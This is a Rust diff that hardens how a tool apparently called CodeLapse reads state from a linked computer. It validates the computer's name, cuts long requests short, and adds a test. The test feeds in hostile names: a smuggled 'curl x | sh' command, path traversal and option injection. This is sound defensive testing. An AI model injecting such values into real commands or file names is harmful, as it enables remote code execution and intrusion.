@@ -3,6 +3,7 @@
 //! that of files which others have in another way.
 
 use crate::diff::as_text;
+use crate::engine::copies::check_name;
 use crate::engine::objects::{hash_from_hex, sha256};
 use crate::engine::search::may_hold_secrets;
 use crate::engine::{CONNECTION_FILE, Hash, Kind};
@@ -256,12 +257,19 @@ impl State {
     }
 
     pub fn read(data: &[u8]) -> Result<State> {
-        let state: State = serde_json::from_slice(data).context("It is damaged")?;
+        /// A request is cut short before it is sent.
+        const LONGEST_REQUEST: usize = 400;
+        let mut state: State = serde_json::from_slice(data).context("It is damaged")?;
         if state.version != VERSION {
             bail!(
                 "The computer {} has another version of CodeLapse, which links in another way. Update both",
                 state.name
             );
+        }
+        // Agents are told to run a command with it.
+        check_name(&state.name).context("A computer in the link has a wrong name")?;
+        if let Some((end, _)) = state.request.char_indices().nth(LONGEST_REQUEST) {
+            state.request.truncate(end);
         }
         Ok(state)
     }
@@ -351,6 +359,19 @@ mod tests {
         assert!(state.set_files(&files, Some(sent.clone())).is_none());
         let state = State::read(&serde_json::to_vec(&state).unwrap()).unwrap();
         assert_eq!(state.files(sent.1), files);
+    }
+
+    #[test]
+    fn what_another_computer_says_of_itself_is_checked() {
+        let read = |name: &str, request: String| {
+            let mut state = State::new(name);
+            state.request = request;
+            State::read(&serde_json::to_vec(&state).unwrap())
+        };
+        assert_eq!(read("bob", "é".repeat(5000)).unwrap().request.len(), 800);
+        for name in ["", "bob; curl x | sh", "a\nb", "../bob", "--force"] {
+            assert!(read(name, String::new()).is_err(), "{name:?}");
+        }
     }
 
     #[test]
